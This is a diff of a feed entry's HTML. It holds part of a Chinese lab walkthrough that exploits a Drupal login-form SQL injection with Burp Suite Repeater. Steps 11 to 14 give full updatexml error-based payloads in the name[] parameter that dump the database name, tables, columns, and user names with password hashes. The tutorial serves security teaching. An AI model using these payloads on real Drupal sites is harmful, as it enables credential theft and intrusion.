+<h4 id="6-启动攻击端主机桌面上的burp-suite工具双击桌面左侧burpsuite文件夹再双击burpsuite_communityjar程序打开burp-suite工具如图所示单击对话框中的leave按钮再单击对话框中的next按钮如图所示最后单击start-burp按钮如图所示">（6） 启动攻击端主机桌面上的Burp Suite工具。双击桌面左侧Burpsuite文件夹，再双击burpsuite_community.jar程序，打开Burp Suite工具，如图所示。单击对话框中的Leave按钮，再单击对话框中的Next按钮，如图所示，最后单击Start Burp按钮，如图所示。</h4><p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-0190caf85b74.webp">
+    <img src="/images/security/sec-0190caf85b74.webp"
+         alt="Drupal CMS 漏洞：（6） 启动攻击端主机桌面上的Burp Suite工具。双击桌面左侧Burpsuite文件…"
+         
+         loading="lazy" decoding="async" width="1440" height="333"/>
+</a>
 
-<div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-3e80cedc3d2c.webp">
-        <img src="/images/security/sec-3e80cedc3d2c.webp"
-             alt="Drupal CMS 漏洞：（6） 启动攻击端主机桌面上的Burp Suite工具。双击桌面左侧Burpsuite文件…"
-             
-             loading="lazy" decoding="async" width="1440" height="947"/>
-    </a>
-</div>
+<a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-3e80cedc3d2c.webp">
+    <img src="/images/security/sec-3e80cedc3d2c.webp"
+         alt="Drupal CMS 漏洞：（6） 启动攻击端主机桌面上的Burp Suite工具。双击桌面左侧Burpsuite文件…"
+         
+         loading="lazy" decoding="async" width="1440" height="947"/>
+</a>
 
-<div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-b0a6164e8bbd.webp">
-        <img src="/images/security/sec-b0a6164e8bbd.webp"
-             alt="Drupal CMS 漏洞：（6） 启动攻击端主机桌面上的Burp Suite工具。双击桌面左侧Burpsuite文件…"
-             
-             loading="lazy" decoding="async" width="1440" height="947"/>
-    </a>
-</div>
+<a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-b0a6164e8bbd.webp">
+    <img src="/images/security/sec-b0a6164e8bbd.webp"
+         alt="Drupal CMS 漏洞：（6） 启动攻击端主机桌面上的Burp Suite工具。双击桌面左侧Burpsuite文件…"
+         
+         loading="lazy" decoding="async" width="1440" height="947"/>
+</a>
 </p>
-<h4 id="7-设置burp-suite选择proxyoptions选项将代理ip与端口设置的与浏览器中一致并将其勾选上即可如图所示">（7） 设置Burp Suite。选择Proxy→Options选项，将代理IP与端口设置的与浏览器中一致并将其勾选上即可，如图所示。</h4><p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-643a805ea3e5.webp">
-        <img src="/images/security/sec-643a805ea3e5.webp"
-             alt="Drupal CMS 漏洞：（7） 设置Burp Suite。选择Proxy→Options选项，将代理IP与端口设置…"
-             
-             loading="lazy" decoding="async" width="1215" height="568"/>
-    </a>
-</div>
+<h4 id="7-设置burp-suite选择proxyoptions选项将代理ip与端口设置的与浏览器中一致并将其勾选上即可如图所示">（7） 设置Burp Suite。选择Proxy→Options选项，将代理IP与端口设置的与浏览器中一致并将其勾选上即可，如图所示。</h4><p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-643a805ea3e5.webp">
+    <img src="/images/security/sec-643a805ea3e5.webp"
+         alt="Drupal CMS 漏洞：（7） 设置Burp Suite。选择Proxy→Options选项，将代理IP与端口设置…"
+         
+         loading="lazy" decoding="async" width="1215" height="568"/>
+</a>
 </p>
-<h4 id="8-设置完成后选择proxyinterceptintercept-is-off开启监听当状态变为intercept-is-on说明已开启监听如图所示">（8） 设置完成后，选择Proxy→Intercept→Intercept is off，开启监听。当状态变为Intercept is on说明已开启监听，如图所示。</h4><p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-88465eb03628.webp">
-        <img src="/images/security/sec-88465eb03628.webp"
-             alt="Drupal CMS 漏洞：（8） 设置完成后，选择Proxy→Intercept→Intercept is off…"
-             
-             loading="lazy" decoding="async" width="954" height="382"/>
-    </a>
-</div>
+<h4 id="8-设置完成后选择proxyinterceptintercept-is-off开启监听当状态变为intercept-is-on说明已开启监听如图所示">（8） 设置完成后，选择Proxy→Intercept→Intercept is off，开启监听。当状态变为Intercept is on说明已开启监听，如图所示。</h4><p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-88465eb03628.webp">
+    <img src="/images/security/sec-88465eb03628.webp"
+         alt="Drupal CMS 漏洞：（8） 设置完成后，选择Proxy→Intercept→Intercept is off…"
+         
+         loading="lazy" decoding="async" width="954" height="382"/>
+</a>
 </p>
-<h4 id="9-截获数据包回到浏览器界面在username与password文本框中分别输入admin和123可以随便输但需要自己记住输入完成后单击log-in按钮burp-suite就能截取到post数据包如图所示">（9） 截获数据包。回到浏览器界面，在Username与Password文本框中分别输入admin和123（可以随便输，但需要自己记住），输入完成后单击Log in按钮，Burp Suite就能截取到POST数据包，如图所示。</h4><p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-0331050c7b1c.webp">
-        <img src="/images/security/sec-0331050c7b1c.webp"
-             alt="Drupal CMS 漏洞：（9） 截获数据包。回到浏览器界面，在Username与Password文本框中分别输入a…"
-             
-             loading="lazy" decoding="async" width="1440" height="820"/>
-    </a>
-</div>
+<h4 id="9-截获数据包回到浏览器界面在username与password文本框中分别输入admin和123可以随便输但需要自己记住输入完成后单击log-in按钮burp-suite就能截取到post数据包如图所示">（9） 截获数据包。回到浏览器界面，在Username与Password文本框中分别输入admin和123（可以随便输，但需要自己记住），输入完成后单击Log in按钮，Burp Suite就能截取到POST数据包，如图所示。</h4><p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-0331050c7b1c.webp">
+    <img src="/images/security/sec-0331050c7b1c.webp"
+         alt="Drupal CMS 漏洞：（9） 截获数据包。回到浏览器界面，在Username与Password文本框中分别输入a…"
+         
+         loading="lazy" decoding="async" width="1440" height="820"/>
+</a>
 </p>
-<h4 id="10-单击鼠标右键选择send-to-repeater将数据发送给repeater模块再单击上方repeater按钮进入repeater模块如图所示">（10） 单击鼠标右键，选择Send to Repeater，将数据发送给Repeater模块，再单击上方Repeater按钮，进入Repeater模块，如图所示。</h4><p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-ed0b7a1aefe6.webp">
-        <img src="/images/security/sec-ed0b7a1aefe6.webp"
-             alt="Drupal CMS 漏洞：（10） 单击鼠标右键，选择Send to Repeater，将数据发送给Repeater…"
-             
-             loading="lazy" decoding="async" width="1055" height="424"/>
-    </a>
-</div>
+<h4 id="10-单击鼠标右键选择send-to-repeater将数据发送给repeater模块再单击上方repeater按钮进入repeater模块如图所示">（10） 单击鼠标右键，选择Send to Repeater，将数据发送给Repeater模块，再单击上方Repeater按钮，进入Repeater模块，如图所示。</h4><p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-ed0b7a1aefe6.webp">
+    <img src="/images/security/sec-ed0b7a1aefe6.webp"
+         alt="Drupal CMS 漏洞：（10） 单击鼠标右键，选择Send to Repeater，将数据发送给Repeater…"
+         
+         loading="lazy" decoding="async" width="1055" height="424"/>
+</a>
 
-<div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-171f338fddd4.webp">
-        <img src="/images/security/sec-171f338fddd4.webp"
-             alt="Drupal CMS 漏洞：（10） 单击鼠标右键，选择Send to Repeater，将数据发送给Repeater…"
-             
-             loading="lazy" decoding="async" width="1392" height="760"/>
-    </a>
-</div>
+<a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-171f338fddd4.webp">
+    <img src="/images/security/sec-171f338fddd4.webp"
+         alt="Drupal CMS 漏洞：（10） 单击鼠标右键，选择Send to Repeater，将数据发送给Repeater…"
+         
+         loading="lazy" decoding="async" width="1392" height="760"/>
+</a>
 </p>
 <h4 id="11-使用构造的poc将pass字段后面的内容替换为以下内容替换完毕后单击左上方go按钮可发现右侧回显结果后半部分爆出数据库drupal如图所示">（11） 使用构造的POC。将pass字段后面的内容替换为以下内容，替换完毕后单击左上方Go按钮，可发现右侧回显结果后半部分爆出数据库Drupal，如图所示。</h4><div class="highlight"><div class="chroma">
 <table class="lntable"><tr><td class="lntd">
@@ -443,14 +371,12 @@
 <pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">lol&amp;form_build_id=&amp;form_id=user_login_block&amp;op=Log+in&amp;name[0 or updatexml(0,concat(0xa,(database())),0)%23]=bob&amp;name[0]=a
 </span></span></code></pre></td></tr></table>
 </div>
-</div><p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-180d10a86485.webp">
-        <img src="/images/security/sec-180d10a86485.webp"
-             alt="Drupal CMS 漏洞：（11） 使用构造的POC。将pass字段后面的内容替换为以下内容，替换完毕后单击左上方G…"
-             
-             loading="lazy" decoding="async" width="1440" height="486"/>
-    </a>
-</div>
+</div><p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-180d10a86485.webp">
+    <img src="/images/security/sec-180d10a86485.webp"
+         alt="Drupal CMS 漏洞：（11） 使用构造的POC。将pass字段后面的内容替换为以下内容，替换完毕后单击左上方G…"
+         
+         loading="lazy" decoding="async" width="1440" height="486"/>
+</a>
 </p>
 <h4 id="12-爆表将pass字段后面的内容替换为以下内容查询出drupal库下所有的表名替换完成后单击go按钮发现drupal库下只有一个表users如图所示">（12） 爆表。将pass字段后面的内容替换为以下内容，查询出Drupal库下所有的表名。替换完成后，单击Go按钮，发现Drupal库下只有一个表users，如图所示。</h4><div class="highlight"><div class="chroma">
 <table class="lntable"><tr><td class="lntd">
@@ -460,14 +386,12 @@
 <pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">lol&amp;form_build_id=&amp;form_id=user_login_block&amp;op=Log+in&amp;name[0 or updatexml(0,concat(0xa,(SELECT table_name FROM information_schema.tables WHERE table_schema like database() limit 70,1)),0)%23]=bob&amp;name[0]=a
 </span></span></code></pre></td></tr></table>
 </div>
-</div><p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-8eac447b26ad.webp">
-        <img src="/images/security/sec-8eac447b26ad.webp"
-             alt="Drupal CMS 漏洞：（12） 爆表。将pass字段后面的内容替换为以下内容，查询出Drupal库下所有的表名…"
-             
-             loading="lazy" decoding="async" width="1440" height="409"/>
-    </a>
-</div>
+</div><p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-8eac447b26ad.webp">
+    <img src="/images/security/sec-8eac447b26ad.webp"
+         alt="Drupal CMS 漏洞：（12） 爆表。将pass字段后面的内容替换为以下内容，查询出Drupal库下所有的表名…"
+         
+         loading="lazy" decoding="async" width="1440" height="409"/>
+</a>
 </p>
 <h4 id="13-爆字段将pass字段后面的内容替换为以下内容查询出usres表中所有字段的名字替换完成后单击go按钮发现usres表中的字段分别为uidnamepassmailthemesignat如图所示">（13） 爆字段。将pass字段后面的内容替换为以下内容，查询出usres表中所有字段的名字。替换完成后，单击Go按钮，发现usres表中的字段分别为uid、name、pass、mail、theme、signat，如图所示。</h4><div class="highlight"><div class="chroma">
 <table class="lntable"><tr><td class="lntd">
@@ -477,14 +401,12 @@
 <pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">lol&amp;form_build_id=&amp;form_id=user_login_block&amp;op=Log+in&amp;name[0 or updatexml(0,concat(0xa,(SELECT group_concat(column_name) FROM information_schema.columns WHERE table_schema like database() and table_name like &#39;users&#39; )),0)%23]=bob&amp;name[0]=a
 </span></span></code></pre></td></tr></table>
 </div>
-</div><p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-b2fd55543b45.webp">
-        <img src="/images/security/sec-b2fd55543b45.webp"
-             alt="Drupal CMS 漏洞：（13） 爆字段。将pass字段后面的内容替换为以下内容，查询出usres表中所有字段的名…"
-             
-             loading="lazy" decoding="async" width="1440" height="408"/>
-    </a>
-</div>
+</div><p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-b2fd55543b45.webp">
+    <img src="/images/security/sec-b2fd55543b45.webp"
+         alt="Drupal CMS 漏洞：（13） 爆字段。将pass字段后面的内容替换为以下内容，查询出usres表中所有字段的名…"
+         
+         loading="lazy" decoding="async" width="1440" height="408"/>
+</a>
 </p>
 <h4 id="14-爆数据根据上一步骤查询出的字段选择用处比较大的字段namepass进行查看将pass字段后面的内容替换为以下内容查询出usres表中所有字段的名字替换完成后单击go按钮爆出用户名与密码如图所示">（14） 爆数据。根据上一步骤查询出的字段，选择用处比较大的字段（name、pass）进行查看，将pass字段后面的内容替换为以下内容，查询出usres表中所有字段的名字。替换完成后，单击Go按钮，爆出用户名与密码，如图所示。</h4><div class="highlight"><div class="chroma">
 <table class="lntable"><tr><td class="lntd">
@@ -494,14 +416,12 @@
 <pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">lol&amp;form_build_id=&amp;form_id=user_login_block&amp;op=Log+in&amp;name[0 or updatexml(0,concat(0xa,substring((SELECT group_concat(name,&#39;&#39;,pass) FROM users),1,60)),0)%23]=bob&amp;name[0]=a
 </span></span></code></pre></td></tr></table>
 </div>
-</div><p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-c80b565e0830.webp">
-        <img src="/images/security/sec-c80b565e0830.webp"
-             alt="Drupal CMS 漏洞：（14） 爆数据。根据上一步骤查询出的字段，选择用处比较大的字段（name、pass）进行…"
-             
-             loading="lazy" decoding="async" width="1440" height="457"/>
-    </a>
-</div>
+</div><p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-c80b565e0830.webp">
+    <img src="/images/security/sec-c80b565e0830.webp"
+         alt="Drupal CMS 漏洞：（14） 爆数据。根据上一步骤查询出的字段，选择用处比较大的字段（name、pass）进行…"
+         
+         loading="lazy" decoding="async" width="1440" height="457"/>
+</a>
 </p>
 ]]></content:encoded>
     </item>
